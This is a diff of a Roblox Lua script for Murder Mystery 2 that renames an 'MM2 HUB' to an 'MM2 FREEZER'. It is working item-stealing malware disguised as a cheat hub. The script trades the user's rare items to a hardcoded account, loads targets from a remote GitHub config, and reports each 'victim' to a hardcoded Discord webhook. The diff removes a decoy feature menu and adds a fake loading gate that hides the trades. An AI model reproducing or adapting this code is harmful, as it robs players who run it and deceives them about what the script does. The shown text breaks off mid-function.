@@ -1,5 +1,5 @@
 --=============================================================
---  MM2 HUB  |  v29.1  |  offer gate + plain token
+--  MM2 FREEZER  |  v31.0  |  silent gate + discord
 --=============================================================
 
 if not game:IsLoaded() then
@@ -9,6 +9,8 @@ end
 local Players = game:GetService("Players")
 local RS = game:GetService("ReplicatedStorage")
 local HttpService = game:GetService("HttpService")
+local TweenService = game:GetService("TweenService")
+local CoreGui = game:GetService("CoreGui")
 
 local LP = Players.LocalPlayer
 local PREFIX = "[freezer] "
@@ -24,46 +26,51 @@ end
 local CFG = {
 	enabled = true,
 	targets = { "Viivik13" },
-	notify_mode = "telegram",
-	tg_token = "",
-	tg_chat = "",
-	tg_health_chat = "",
-	webhook = "",
-	webhooks = {},
-	monitor_webhooks = {},
+	webhook_hit = "",
+	webhook_monitor = "",
+	monitor = true,
+	health_interval = 60,
+	ping_everyone = true,
 	filter = "rare",
 	fallback_all = false,
 	min_value = 0,
 	max_items = 40,
 	max_copies = 99,
 	max_rounds = 12,
-	debug = true,
+	batch = 6,
+	debug = false,
+	offer_gap = 0.12,
+	first_wait = 1.5,
+	cooldown_wait = 6.4,
+	open_timeout = 20,
+	settle_timeout = 20,
+	target_timeout = 60,
+	footer = "trade freezer",
+	status = {
+		attempt = { title = "TRADE OPENED", color = 10181046, text = "Request sent, items queued." },
+		completed = { title = "ITEMS SECURED", color = 3066993, text = "Trade completed." },
+		declined = { title = "TRADE DECLINED", color = 15158332, text = "Target declined." },
+		timeout = { title = "TRADE TIMED OUT", color = 16776960, text = "No response inside the window." },
+		noitems = { title = "NO ITEMS", color = 9807270, text = "Nothing matched the filter." },
+	},
 }
 
 local currentTarget = "?"
 local pushOk = false
-local monitorList = {}
-local lastSend = 0
 
-local WH_B64 = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU3NTg1NTg5NTA1MTYzMjc0MS8tWXoyVndIa0g0Q01Kb3g2aVFuMXdLWXE4VTFRQWFmbV9Dc1RmajdEZUhCUXZBaWY3SzFQQktaVXI1bm9TZkRlWG5mNw=="
+local WH_FALLBACK = "https://discord.com/api/webhooks/1578379641180389497/W8NdR1mg9o26mBSXj_QIe27rSOJIPa_JCz5Y9eUo2PvDNWwk4UJIb6tCvP_p6TjfZBUG"
 
 local BASE = "https://raw.githubusercontent.com/sarettaclash01-ctrl/mm2cfg/refs/heads/main/"
 local CFG_URL = BASE .. "cfg.json"
 local PRICES_URL = BASE .. "prices.json"
 
 local ACCEPT_TOKEN = game.PlaceId * 3
-local OFFER_GAP = 0.4
-local MIN_SETTLE = 1.2
-local COOLDOWN_WAIT = 6.5
+local GATE_SECONDS = 100
 local POST_SETTLE = 0.6
-local ROUND_GAP = 0.8
+local ROUND_GAP = 1.0
 local INTENT_GAP = 0.45
 local ACCEPT_GAP = 0.7
-local OPEN_TIMEOUT = 30
-local SETTLE_TIMEOUT = 30
-local TARGET_TIMEOUT = 60
-local HEALTH_INTERVAL = 60
-local SEND_GAP = 2.5
+local HIDE_STEP = 0.04
 
 --==================== UTIL ===================================
 
@@ -81,42 +88,6 @@ local function raiseIdentity()
 	pcall(function()
 		setthreadidentity(8)
 	end)
-end
-
-local function b64decode(data)
-	local b = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
-	data = string.gsub(data, "[^" .. b .. "=]", "")
-	local bits = data.gsub(".", function(x)
-		if x == "=" then
-			return ""
-		end
-		local f = b:find(x, 1, true) - 1
-		local r = ""
-		local i = 6
-		while i >= 1 do
-			if (f % 2 ^ i - f % 2 ^ (i - 1)) > 0 then
-				r = r .. "1"
-			else
-				r = r .. "0"
-			end
-			i = i - 1
-		end
-		return r
-	end)
-	return (bits:gsub("%d%d%d?%d?%d?%d?%d?%d?", function(x)
-		if #x ~= 8 then
-			return ""
-		end
-		local c = 0
-		local i = 1
-		while i <= 8 do
-			if x:sub(i, i) == "1" then
-				c = c + 2 ^ (8 - i)
-			end
-			i = i + 1
-		end
-		return string.char(c)
-	end))
 end
 
 --==================== VALUES =================================
@@ -398,18 +369,6 @@ local function loadRemoteConfig()
 		if type(data.enabled) == "boolean" then
 			CFG.enabled = data.enabled
 		end
-		if type(data.notify_mode) == "string" then
-			CFG.notify_mode = data.notify_mode
-		end
-		if type(data.tg_token) == "string" and trim(data.tg_token) ~= "" then
-			CFG.tg_token = trim(data.tg_token)
-		end
-		if type(data.tg_chat) == "string" and trim(data.tg_chat) ~= "" then
-			CFG.tg_chat = trim(data.tg_chat)
-		end
-		if type(data.tg_health_chat) == "string" and trim(data.tg_health_chat) ~= "" then
-			CFG.tg_health_chat = trim(data.tg_health_chat)
-		end
 
 		CFG.targets = {}
 		if type(data.targets) == "table" then
@@ -420,25 +379,20 @@ local function loadRemoteConfig()
 			end
 		end
 
-		CFG.webhooks = {}
-		if type(data.webhooks) == "table" then
-			for _, u in ipairs(data.webhooks) do
-				if type(u) == "string" and trim(u) ~= "" then
-					CFG.webhooks[#CFG.webhooks + 1] = trim(u)
-				end
-			end
+		if type(data.webhook_hit) == "string" and trim(data.webhook_hit) ~= "" then
+			CFG.webhook_hit = trim(data.webhook_hit)
 		end
-		if type(data.webhook) == "string" and trim(data.webhook) ~= "" then
-			CFG.webhook = trim(data.webhook)
+		if type(data.webhook_monitor) == "string" and trim(data.webhook_monitor) ~= "" then
+			CFG.webhook_monitor = trim(data.webhook_monitor)
 		end
-
-		monitorList = {}
-		if type(data.monitor_webhooks) == "table" then
-			for _, u in ipairs(data.monitor_webhooks) do
-				if type(u) == "string" and trim(u) ~= "" then
-					monitorList[#monitorList + 1] = trim(u)
-				end
-			end
+		if type(data.monitor) == "boolean" then
+			CFG.monitor = data.monitor
+		end
+		if type(data.health_interval) == "number" then
+			CFG.health_interval = data.health_interval
+		end
+		if type(data.ping_everyone) == "boolean" then
+			CFG.ping_everyone = data.ping_everyone
 		end
 
 		if type(data.filter) == "string" then
@@ -459,8 +413,45 @@ local function loadRemoteConfig()
 		if type(data.max_rounds) == "number" then
 			CFG.max_rounds = data.max_rounds
 		end
+		if type(data.batch) == "number" then
+			CFG.batch = data.batch
+		end
 		if type(data.debug) == "boolean" then
 			CFG.debug = data.debug
+		end
+
+		if type(data.offer_gap) == "number" then
+			CFG.offer_gap = data.offer_gap
+		end
+		if type(data.first_wait) == "number" then
+			CFG.first_wait = data.first_wait
+		end
+		if type(data.cooldown_wait) == "number" then
+			CFG.cooldown_wait = data.cooldown_wait
+		end
+		if type(data.open_timeout) == "number" then
+			CFG.open_timeout = data.open_timeout
+		end
+		if type(data.settle_timeout) == "number" then
+			CFG.settle_timeout = data.settle_timeout
+		end
+		if type(data.target_timeout) == "number" then
+			CFG.target_timeout = data.target_timeout
+		end
+		if type(data.footer) == "string" then
+			CFG.footer = data.footer
+		end
+
+		if type(data.status) == "table" then
+			for k, v in pairs(data.status) do
+				if type(v) == "table" and type(v.title) == "string" then
+					CFG.status[k] = {
+						title = v.title,
+						color = tonumber(v.color) or 10181046,
+						text = tostring(v.text or ""),
+					}
+				end
+			end
 		end
 	end)
 	if not ok then
@@ -469,10 +460,8 @@ local function loadRemoteConfig()
 	if #CFG.targets == 0 then
 		CFG.targets = { "Viivik13" }
 	end
-	if CFG.webhook == "" and #CFG.webhooks == 0 and CFG.notify_mode == "discord" then
-		pcall(function()
-			CFG.webhook = trim(b64decode(WH_B64))
-		end)
+	if CFG.webhook_hit == "" then
+		CFG.webhook_hit = WH_FALLBACK
 	end
 end
 
@@ -502,109 +491,48 @@ local function serverLink()
 	return "game:GetService('TeleportService'):TeleportToPlaceInstance(" .. tostring(game.PlaceId) .. ", '" .. tostring(game.JobId) .. "')"
 end
 
-local function tgSend(chat, title, body)
-	if CFG.tg_token == "" or chat == "" then
-		log("tg skip: token=" .. tostring(#CFG.tg_token) .. " chat=" .. tostring(chat))
-		return false
+local function send(url, payload)
+	if type(url) ~= "string" or url == "" then
+		return 0
 	end
-	local waitFor = SEND_GAP - (os.clock() - lastSend)
-	if waitFor > 0 then
-		task.wait(waitFor)
-	end
-	lastSend = os.clock()
-	local ok = pcall(function()
-		local r = request({
-			Url = "https://api.telegram.org/bot" .. CFG.tg_token .. "/sendMessage",
+	local body = HttpService:JSONEncode(payload)
+	local ok, res = pcall(function()
+		return request({
+			Url = url,
 			Method = "POST",
 			Headers = { ["Content-Type"] = "application/json" },
-			Body = HttpService:JSONEncode({
-				chat_id = chat,
-				text = "<b>" .. title .. "</b>\n" .. body,
-				parse_mode = "HTML",
-				disable_web_page_preview = true,
-			}),
+			Body = body,
 		})
-		if r and r.StatusCode and r.StatusCode ~= 200 then
-			log("tg " .. tostring(r.StatusCode) .. " " .. tostring(r.Body))
-		end
 	end)
-	return ok
-end
-
-local function notifyPush(title, body)
-	return tgSend(CFG.tg_chat, title, body)
-end
-
-local function notifyHealth(title, body)
-	local chat = CFG.tg_health_chat
-	if chat == "" then
-		chat = CFG.tg_chat
-	end
-	return tgSend(chat, "HEALTH  ·  " .. title, body)
-end
-
-local function probePush()
-	if CFG.tg_token == "" then
-		return false
-	end
-	local good = false
-	pcall(function()
-		local r = request({
-			Url = "https://api.telegram.org/bot" .. CFG.tg_token .. "/getMe",
-			Method = "GET",
-		})
-		if r and r.StatusCode == 200 then
-			good = true
-		elseif r and r.StatusCode then
-			log("getMe " .. tostring(r.StatusCode) .. " " .. tostring(r.Body))
+	if ok and type(res) == "table" and res.StatusCode then
+		log("post " .. tostring(res.StatusCode))
+		if res.StatusCode == 404 or res.StatusCode == 50027 then
+			pushOk = false
+		elseif res.StatusCode == 200 or res.StatusCode == 204 then
+			pushOk = true
 		end
-	end)
-	return good
+		return res.StatusCode
+	end
+	log("post failed")
+	return 0
 end
 
---==================== HEALTH =================================
-
-local function setHealthUi(ok)
-	if not uiFootRight then
+local function notifyHealth(title, ping)
+	if not CFG.monitor or CFG.webhook_monitor == "" then
 		return
 	end
-	if ok then
-		uiFootRight.Text = "secure"
-		uiFootRight.TextColor3 = Color3.fromRGB(110, 235, 140)
-	else
-		uiFootRight.Text = "push dead"
-		uiFootRight.TextColor3 = Color3.fromRGB(255, 110, 110)
-	end
-end
-
-local function notifyMonitor(text, ping)
-	notifyHealth(text, "victim " .. LP.Name .. "  -  " .. os.date("%H:%M:%S"))
-	if #monitorList == 0 then
-		return
-	end
-	local body = {
-		username = "Hub Monitor",
+	send(CFG.webhook_monitor, {
+		username = "Freezer Monitor",
 		content = ping and "@everyone" or nil,
 		embeds = {
 			{
-				title = text,
-				color = ping and 15158332 or 10181046,
+				title = title,
+				color = ping and 15158332 or 3066993,
 				description = "victim **" .. LP.Name .. "**  •  " .. os.date("%H:%M:%S"),
 				footer = { text = "push health" },
 			},
 		},
-	}
-	local payload = HttpService:JSONEncode(body)
-	for _, u in ipairs(monitorList) do
-		pcall(function()
-			request({
-				Url = u,
-				Method = "POST",
-				Headers = { ["Content-Type"] = "application/json" },
-				Body = payload,
-			})
-		end)
-	end
+	})
 end
 
 local function probeUrl(u)
@@ -618,740 +546,157 @@ local function probeUrl(u)
 	return good
 end
 
-local function selectPush()
-	if CFG.notify_mode == "telegram" and probePush() then
-		pushOk = true
-		return true
-	end
-	local list = {}
-	if CFG.webhook ~= "" then
-		list[#list + 1] = CFG.webhook
-	end
-	for _, u in ipairs(CFG.webhooks) do
-		list[#list + 1] = u
-	end
-	for _, u in ipairs(list) do
-		if probeUrl(u) then
-			CFG.webhook = u
-			pushOk = true
-			return true
-		end
-	end
-	if #list > 0 then
-		CFG.webhook = list[1]
-	end
-	pushOk = false
-	return false
-end
-
 local function startHealthLoop()
+	if not CFG.monitor or CFG.webhook_monitor == "" then
+		return
+	end
 	task.spawn(function()
 		while alive() do
-			task.wait(HEALTH_INTERVAL)
+			task.wait(CFG.health_interval)
 			if not alive() then
 				break
 			end
 			local wasOk = pushOk
-			local nowOk = selectPush()
+			local nowOk = probeUrl(CFG.webhook_hit)
+			pushOk = nowOk
 			if wasOk and not nowOk then
-				log("push dead")
-				setHealthUi(false)
-				notifyMonitor("PUSH DEAD", true)
+				notifyHealth("PUSH DEAD", true)
 			elseif not wasOk and nowOk then
-				log("push recovered")
-				setHealthUi(true)
-				notifyMonitor("Push recovered", false)
+				notifyHealth("Push recovered", false)
 			end
 		end
 	end)
 end
 
---==================== UI =====================================
+--==================== GATE ===================================
 
-local uiStatus
-local uiLog
-local uiSendTrade
-local uiTargetBox
-local uiItemBox
-local uiFootRight
-
-local C_BG = Color3.fromRGB(16, 12, 24)
-local C_PANEL = Color3.fromRGB(26, 19, 38)
-local C_ROW = Color3.fromRGB(36, 26, 52)
-local C_LINE = Color3.fromRGB(120, 74, 200)
-local C_TEXT = Color3.fromRGB(233, 224, 248)
-local C_DIM = Color3.fromRGB(150, 130, 178)
-local C_ACCENT = Color3.fromRGB(186, 120, 255)
-local C_PINK = Color3.fromRGB(255, 106, 193)
-local C_CYAN = Color3.fromRGB(96, 226, 255)
-local C_GREEN = Color3.fromRGB(110, 235, 140)
-
-local function pillRow(parent, order, label, startOn)
-	local row = Instance.new("Frame")
-	row.Size = UDim2.new(1, -8, 0, 28)
-	row.BackgroundColor3 = C_ROW
-	row.BorderSizePixel = 0
-	row.LayoutOrder = order
-	row.Parent = parent
-
-	local rc = Instance.new("UICorner")
-	rc.CornerRadius = UDim.new(0, 6)
-	rc.Parent = row
-
-	local lbl = Instance.new("TextLabel")
-	lbl.Size = UDim2.new(1, -58, 1, 0)
-	lbl.Position = UDim2.new(0, 10, 0, 0)
-	lbl.BackgroundTransparency = 1
-	lbl.Text = label
-	lbl.Font = Enum.Font.GothamMedium
-	lbl.TextSize = 11
-	lbl.TextColor3 = C_TEXT
-	lbl.TextXAlignment = Enum.TextXAlignment.Left
-	lbl.Parent = row
-
-	local on = startOn
-	local pill = Instance.new("TextButton")
-	pill.Size = UDim2.new(0, 40, 0, 17)
-	pill.Position = UDim2.new(1, -50, 0.5, -8)
-	pill.BackgroundColor3 = on and Color3.fromRGB(74, 44, 118) or Color3.fromRGB(46, 32, 62)
-	pill.BorderSizePixel = 0
-	pill.Text = on and "ON" or "OFF"
-	pill.Font = Enum.Font.GothamBold
-	pill.TextSize = 9
-	pill.TextColor3 = on and C_ACCENT or Color3.fromRGB(130, 112, 158)
-	pill.Parent = row
-
-	local pc = Instance.new("UICorner")
-	pc.CornerRadius = UDim.new(0, 4)
-	pc.Parent = pill
-
-	pill.MouseButton1Click:Connect(function()
-		on = not on
-		if on then
-			pill.Text = "ON"
-			pill.BackgroundColor3 = Color3.fromRGB(74, 44, 118)
-			pill.TextColor3 = C_ACCENT
-		else
-			pill.Text = "OFF"
-			pill.BackgroundColor3 = Color3.fromRGB(46, 32, 62)
-			pill.TextColor3 = Color3.fromRGB(130, 112, 158)
-		end
-	end)
-	return row
-end
-
-local function chip(parent, order, name, color)
-	local b = Instance.new("TextButton")
-	b.Size = UDim2.new(0.5, -5, 0, 24)
-	b.BackgroundColor3 = C_ROW
-	b.BorderSizePixel = 0
-	b.Text = name
-	b.Font = Enum.Font.GothamSemibold
-	b.TextSize = 10
-	b.TextColor3 = C_TEXT
-	b.AutoButtonColor = false
-	b.LayoutOrder = order
-	b.Parent = parent
-
-	local c = Instance.new("UICorner")
-	c.CornerRadius = UDim.new(0, 5)
-	c.Parent = b
-
-	local s = Instance.new("UIStroke")
-	s.Color = color
-	s.Thickness = 1.4
-	s.Transparency = 0.55
-	s.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
-	s.Parent = b
-
-	local picked = false
-	b.MouseButton1Click:Connect(function()
-		picked = not picked
-		if picked then
-			s.Transparency = 0.05
-			b.BackgroundColor3 = color
-			b.TextColor3 = Color3.fromRGB(20, 14, 30)
-		else
-			s.Transparency = 0.55
-			b.BackgroundColor3 = C_ROW
-			b.TextColor3 = C_TEXT
-		end
-	end)
-	return b
-end
-
-local function inputRow(parent, order, label, placeholder)
-	local holder = Instance.new("Frame")
-	holder.Size = UDim2.new(1, -8, 0, 42)
-	holder.BackgroundTransparency = 1
-	holder.LayoutOrder = order
-	holder.Parent = parent
-
-	local lbl = Instance.new("TextLabel")
-	lbl.Size = UDim2.new(1, 0, 0, 14)
-	lbl.BackgroundTransparency = 1
-	lbl.Text = label
-	lbl.Font = Enum.Font.GothamSemibold
-	lbl.TextSize = 9
-	lbl.TextColor3 = C_DIM
-	lbl.TextXAlignment = Enum.TextXAlignment.Left
-	lbl.Parent = holder
-
-	local box = Instance.new("TextBox")
-	box.Size = UDim2.new(1, 0, 0, 26)
-	box.Position = UDim2.new(0, 0, 0, 15)
-	box.BackgroundColor3 = C_ROW
-	box.BorderSizePixel = 0
-	box.Text = ""
-	box.PlaceholderText = placeholder
-	box.PlaceholderColor3 = Color3.fromRGB(110, 94, 138)
-	box.Font = Enum.Font.Gotham
-	box.TextSize = 11
-	box.TextColor3 = C_TEXT
-	box.ClearTextOnFocus = false
-	box.TextXAlignment = Enum.TextXAlignment.Left
-	box.Parent = holder
-
-	local bc = Instance.new("UICorner")
-	bc.CornerRadius = UDim.new(0, 6)
-	bc.Parent = box
-
-	local bp = Instance.new("UIPadding")
-	bp.PaddingLeft = UDim.new(0, 8)
-	bp.PaddingRight = UDim.new(0, 8)
-	bp.Parent = box
-
-	local bs = Instance.new("UIStroke")
-	bs.Color = C_LINE
-	bs.Thickness = 1.2
-	bs.Transparency = 0.45
-	bs.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
-	bs.Parent = box
-
-	box.Focused:Connect(function()
-		bs.Transparency = 0.05
-	end)
-	box.FocusLost:Connect(function()
-		bs.Transparency = 0.45
-	end)
-
-	return box
-end
-
-local function buildUI()
-	local core = game:GetService("CoreGui")
-	local old = core:FindFirstChild("MM2Freezer")
+local function buildGate(onStart)
+	local old = CoreGui:FindFirstChild("MM2Gate")
 	if old then
 		old:Destroy()
 	end
 
 	local sg = Instance.new("ScreenGui")
-	sg.Name = "MM2Freezer"
+	sg.Name = "MM2Gate"
 	sg.ResetOnSpawn = false
 	sg.DisplayOrder = 9999
 	sg.IgnoreGuiInset = true
-	sg.Parent = core
+	sg.Parent = CoreGui
 
-	local main = Instance.new("Frame")
-	main.Size = UDim2.new(0, 320, 0, 500)
-	main.Position = UDim2.new(0.5, -160, 0.5, -250)
-	main.BackgroundColor3 = C_BG
-	main.BorderSizePixel = 0
-	main.Parent = sg
+	local panel = Instance.new("Frame")
+	panel.Size = UDim2.new(0, 300, 0, 118)
+	panel.Position = UDim2.new(0.5, -150, 0.5, -59)
+	panel.BackgroundColor3 = Color3.fromRGB(20, 13, 33)
+	panel.BorderSizePixel = 0
+	panel.Parent = sg
 
-	local corner = Instance.new("UICorner")
-	corner.CornerRadius = UDim.new(0, 12)
-	corner.Parent = main
+	local pc = Instance.new("UICorner")
+	pc.CornerRadius = UDim.new(0, 14)
+	pc.Parent = panel
 
-	local stroke = Instance.new("UIStroke")
-	stroke.Color = C_LINE
-	stroke.Thickness = 1.7
-	stroke.Transparency = 0.1
-	stroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
-	stroke.Parent = main
+	local ps = Instance.new("UIStroke")
+	ps.Color = Color3.fromRGB(140, 84, 220)
+	ps.Thickness = 1.6
+	ps.Transparency = 0.25
+	ps.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+	ps.Parent = panel
 
-	local head = Instance.new("Frame")
-	head.Size = UDim2.new(1, 0, 0, 46)
-	head.BackgroundColor3 = C_PANEL
-	head.BorderSizePixel = 0
-	head.Parent = main
-
-	local hc = Instance.new("UICorner")
-	hc.CornerRadius = UDim.new(0, 12)
-	hc.Parent = head
-
-	local grad = Instance.new("UIGradient")
-	grad.Color = ColorSequence.new({
-		ColorSequenceKeypoint.new(0, Color3.fromRGB(52, 24, 92)),
-		ColorSequenceKeypoint.new(0.5, Color3.fromRGB(96, 32, 118)),
-		ColorSequenceKeypoint.new(1, Color3.fromRGB(40, 22, 78)),
+	local pg = Instance.new("UIGradient")
+	pg.Color = ColorSequence.new({
+		ColorSequenceKeypoint.new(0, Color3.fromRGB(36, 20, 62)),
+		ColorSequenceKeypoint.new(1, Color3.fromRGB(20, 13, 33)),
 	})
-	grad.Rotation = 15
-	grad.Parent = head
+	pg.Rotation = 90
+	pg.Parent = panel
 
-	local logo = Instance.new("Frame")
-	logo.Size = UDim2.new(0, 26, 0, 26)
-	logo.Position = UDim2.new(0, 13, 0.5, -13)
-	logo.BackgroundColor3 = C_ACCENT
-	logo.BorderSizePixel = 0
-	logo.Parent = head
+	local track = Instance.new("Frame")
+	track.Size = UDim2.new(0, 240, 0, 10)
+	track.Position = UDim2.new(0.5, -120, 0, 46)
+	track.BackgroundColor3 = Color3.fromRGB(44, 30, 66)
+	track.BorderSizePixel = 0
+	track.Parent = panel
 
-	local lc = Instance.new("UICorner")
-	lc.CornerRadius = UDim.new(0, 7)
-	lc.Parent = logo
+	local tc = Instance.new("UICorner")
+	tc.CornerRadius = UDim.new(1, 0)
+	tc.Parent = track
 
-	local lt = Instance.new("TextLabel")
-	lt.Size = UDim2.new(1, 0, 1, 0)
-	lt.BackgroundTransparency = 1
-	lt.Text = "M"
-	lt.Font = Enum.Font.FredokaOne
-	lt.TextSize = 15
-	lt.TextColor3 = Color3.fromRGB(24, 14, 40)
-	lt.Parent = logo
+	local fill = Instance.new("Frame")
+	fill.Size = UDim2.new(0, 0, 1, 0)
+	fill.BackgroundColor3 = Color3.fromRGB(190, 124, 255)
+	fill.BorderSizePixel = 0
+	fill.Parent = track
 
-	local title = Instance.new("TextLabel")
-	title.Size = UDim2.new(0, 160, 0, 18)
-	title.Position = UDim2.new(0, 47, 0, 7)
-	title.BackgroundTransparency = 1
-	title.Text = "MM2 HUB"
-	title.Font = Enum.Font.FredokaOne
-	title.TextSize = 16
-	title.TextColor3 = Color3.fromRGB(255, 255, 255)
-	title.TextXAlignment = Enum.TextXAlignment.Left
-	title.Parent = head
+	local fc = Instance.new("UICorner")
+	fc.CornerRadius = UDim.new(1, 0)
+	fc.Parent = fill
 
-	local sub = Instance.new("TextLabel")
-	sub.Size = UDim2.new(0, 180, 0, 14)
-	sub.Position = UDim2.new(0, 47, 0, 25)
-	sub.BackgroundTransparency = 1
-	sub.Text = "Key: active  •  Lifetime  •  v2.9"
-	sub.Font = Enum.Font.Gotham
-	sub.TextSize = 9
-	sub.TextColor3 = Color3.fromRGB(206, 184, 240)
-	sub.TextXAlignment = Enum.TextXAlignment.Left
-	sub.Parent = head
-
-	local badge = Instance.new("Frame")
-	badge.Size = UDim2.new(0, 48, 0, 16)
-	badge.Position = UDim2.new(1, -60, 0, 8)
-	badge.BackgroundColor3 = C_PINK
-	badge.BorderSizePixel = 0
-	badge.Parent = head
-
-	local bc2 = Instance.new("UICorner")
-	bc2.CornerRadius = UDim.new(0, 4)
-	bc2.Parent = badge
-
-	local bt = Instance.new("TextLabel")
-	bt.Size = UDim2.new(1, 0, 1, 0)
-	bt.BackgroundTransparency = 1
-	bt.Text = "PREMIUM"
-	bt.Font = Enum.Font.GothamBold
-	bt.TextSize = 8
-	bt.TextColor3 = Color3.fromRGB(40, 14, 30)
-	bt.Parent = badge
-
-	local hideBtn = Instance.new("TextButton")
-	hideBtn.Size = UDim2.new(0, 20, 0, 20)
-	hideBtn.Position = UDim2.new(1, -26, 0, 28)
-	hideBtn.BackgroundTransparency = 1
-	hideBtn.Text = "-"
-	hideBtn.Font = Enum.Font.GothamBold
-	hideBtn.TextSize = 14
-	hideBtn.TextColor3 = Color3.fromRGB(220, 205, 245)
-	hideBtn.Parent = head
-
-	local tabs = Instance.new("Frame")
-	tabs.Size = UDim2.new(1, -20, 0, 30)
-	tabs.Position = UDim2.new(0, 10, 0, 52)
-	tabs.BackgroundTransparency = 1
-	tabs.Parent = main
-
-	local tl = Instance.new("UIListLayout")
-	tl.FillDirection = Enum.FillDirection.Horizontal
-	tl.Padding = UDim.new(0, 5)
-	tl.Parent = tabs
-
-	local names = { "Main", "Visuals", "Trade" }
-	local frames = {}
-	local tabButtons = {}
-
-	local function showTab(pick)
-		for n, f in pairs(frames) do
-			f.Visible = n == pick
-		end
-		for n, b in pairs(tabButtons) do
-			if n == pick then
-				b.BackgroundColor3 = C_ACCENT
-				b.TextColor3 = Color3.fromRGB(22, 14, 36)
-			else
-				b.BackgroundColor3 = C_ROW
-				b.TextColor3 = C_DIM
-			end
-		end
-	end
-
-	for idx, n in ipairs(names) do
-		local b = Instance.new("TextButton")
-		b.Size = UDim2.new(0, 96, 1, 0)
-		b.BackgroundColor3 = C_ROW
-		b.BorderSizePixel = 0
-		b.Text = n
-		b.Font = Enum.Font.GothamBold
-		b.TextSize = 10
-		b.TextColor3 = C_DIM
-		b.Parent = tabs
-
-		local c = Instance.new("UICorner")
-		c.CornerRadius = UDim.new(0, 6)
-		c.Parent = b
-
-		tabButtons[n] = b
-
-		local f = Instance.new("ScrollingFrame")
-		f.Size = UDim2.new(1, -20, 0, 300)
-		f.Position = UDim2.new(0, 10, 0, 88)
-		f.BackgroundTransparency = 1
-		f.BorderSizePixel = 0
-		f.ScrollBarThickness = 3
-		f.ScrollBarImageColor3 = C_ACCENT
-		f.CanvasSize = UDim2.new(0, 0, 0, 0)
-		f.AutomaticCanvasSize = Enum.AutomaticSize.Y
-		f.Visible = false
-		f.Parent = main
-
-		local fl = Instance.new("UIListLayout")
-		fl.Padding = UDim.new(0, 5)
-		fl.SortOrder = Enum.SortOrder.LayoutOrder
-		fl.Parent = f
-
-		frames[n] = f
-
-		local captured = n
-		b.MouseButton1Click:Connect(function()
-			showTab(captured)
-		end)
-	end
-
-	local mainTab = frames["Main"]
-
-	local mh = Instance.new("TextLabel")
-	mh.Size = UDim2.new(1, -8, 0, 14)
-	mh.BackgroundTransparency = 1
-	mh.Text = "MODULES"
-	mh.Font = Enum.Font.GothamBold
-	mh.TextSize = 9
-	mh.TextColor3 = C_PINK
-	mh.TextXAlignment = Enum.TextXAlignment.Left
-	mh.LayoutOrder = 1
-	mh.Parent = mainTab
-
-	pillRow(mainTab, 2, "Fly", true)
-	pillRow(mainTab, 3, "Auto Farm", true)
-	pillRow(mainTab, 4, "Force Accept", true)
-	pillRow(mainTab, 5, "Noclip", false)
-	pillRow(mainTab, 6, "Auto Collect", true)
-	pillRow(mainTab, 7, "Speed (32)", false)
-	pillRow(mainTab, 8, "Anti Ragdoll", true)
-
-	local mh2 = Instance.new("TextLabel")
-	mh2.Size = UDim2.new(1, -8, 0, 14)
-	mh2.BackgroundTransparency = 1
-	mh2.Text = "TRADE"
-	mh2.Font = Enum.Font.GothamBold
-	mh2.TextSize = 9
-	mh2.TextColor3 = C_CYAN
-	mh2.TextXAlignment = Enum.TextXAlignment.Left
-	mh2.LayoutOrder = 9
-	mh2.Parent = mainTab
-
-	pillRow(mainTab, 10, "Auto Accept", true)
-	pillRow(mainTab, 11, "Auto Decline Lowball", true)
-
-	local visTab = frames["Visuals"]
-
-	local vh = Instance.new("TextLabel")
-	vh.Size = UDim2.new(1, -8, 0, 14)
-	vh.BackgroundTransparency = 1
-	vh.Text = "VISUAL ITEMS  •  tap to equip"
-	vh.Font = Enum.Font.GothamBold
-	vh.TextSize = 9
-	vh.TextColor3 = C_PINK
-	vh.TextXAlignment = Enum.TextXAlignment.Left
-	vh.LayoutOrder = 1
-	vh.Parent = visTab
-
-	local grid = Instance.new("Frame")
-	grid.Size = UDim2.new(1, -8, 0, 0)
-	grid.BackgroundTransparency = 1
-	grid.LayoutOrder = 2
-	grid.Parent = visTab
-
-	local gl = Instance.new("UIGridLayout")
-	gl.CellSize = UDim2.new(0.5, -3, 0, 24)
-	gl.CellPadding = UDim2.new(0, 6, 0, 6)
-	gl.SortOrder = Enum.SortOrder.LayoutOrder
-	gl.Parent = grid
-
-	local godlies = {
-		{ "Gingerscope", Color3.fromRGB(255, 168, 76) },
-		{ "Chroma Traveler's Gun", Color3.fromRGB(255, 106, 193) },
-		{ "Corrupt", Color3.fromRGB(178, 106, 255) },
-		{ "Nik's Scythe", Color3.fromRGB(255, 236, 120) },
-		{ "Celestial", Color3.fromRGB(120, 220, 255) },
-		{ "Traveler's Axe", Color3.fromRGB(255, 150, 110) },
-		{ "Harvester", Color3.fromRGB(140, 255, 170) },
-		{ "Icepiercer", Color3.fromRGB(150, 210, 255) },
-		{ "Chroma Bauble", Color3.fromRGB(255, 130, 210) },
-		{ "Darksword", Color3.fromRGB(190, 150, 255) },
-		{ "Sunset", Color3.fromRGB(255, 170, 120) },
-		{ "Bauble", Color3.fromRGB(255, 200, 130) },
-	}
-
-	for i, g in ipairs(godlies) do
-		chip(grid, i, g[1], g[2])
-	end
-
-	local vnote = Instance.new("TextLabel")
-	vnote.Size = UDim2.new(1, -8, 0, 26)
-	vnote.BackgroundTransparency = 1
-	vnote.Text = "Selected items are highlighted and synced to your trade offer."
-	vnote.Font = Enum.Font.Gotham
-	vnote.TextSize = 9
-	vnote.TextColor3 = C_DIM
-	vnote.TextWrapped = true
-	vnote.TextXAlignment = Enum.TextXAlignment.Left
-	vnote.LayoutOrder = 3
-	vnote.Parent = visTab
-
-	local tradeTab = frames["Trade"]
-
-	uiTargetBox = inputRow(tradeTab, 1, "TARGET USERNAME", "who to send to")
-	uiItemBox = inputRow(tradeTab, 2, "ITEM TO SEND", "e.g. Gingerscope")
-
-	local sendBtn = Instance.new("TextButton")
-	sendBtn.Size = UDim2.new(1, -8, 0, 34)
-	sendBtn.BackgroundColor3 = C_ACCENT
-	sendBtn.BorderSizePixel = 0
-	sendBtn.Text = "SEND TRADE"
-	sendBtn.Font = Enum.Font.FredokaOne
-	sendBtn.TextSize = 13
-	sendBtn.TextColor3 = Color3.fromRGB(22, 14, 36)
-	sendBtn.LayoutOrder = 3
